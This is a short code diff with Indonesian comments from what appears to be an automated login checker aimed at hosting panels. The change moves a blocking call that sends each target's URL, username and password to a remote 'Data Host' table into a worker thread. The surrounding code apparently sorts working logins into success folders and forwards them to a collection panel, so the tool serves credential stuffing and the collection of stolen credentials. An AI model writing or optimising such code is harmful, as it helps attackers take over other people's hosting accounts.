@@ -1,5 +1,6 @@
 """Login checker utama untuk hosting panel."""
 
+import asyncio
 import os
 import re
 
@@ -329,7 +330,11 @@ async def process_target(browser, domain, url, username, password, sem, checked_
 
                 table_category = "success" if save_dir.startswith(SUCCESS_DIR_PREFIX) else "ssiapa"
                 try:
-                    send_to_table(table_category, url, username, password, label=domain)
+                    # send_to_table pakai requests (sync/blocking) - lempar ke
+                    # thread terpisah supaya tidak membekukan event loop
+                    # asyncio (dan task lain yang sedang jalan paralel) kalau
+                    # panel MDCP lambat merespon atau network hang.
+                    await asyncio.to_thread(send_to_table, table_category, url, username, password, label=domain)
                 except Exception as exc:
                     print(Fore.YELLOW + f"{tag} WARN   -> Gagal kirim Tabel Data Host: {exc}")
 
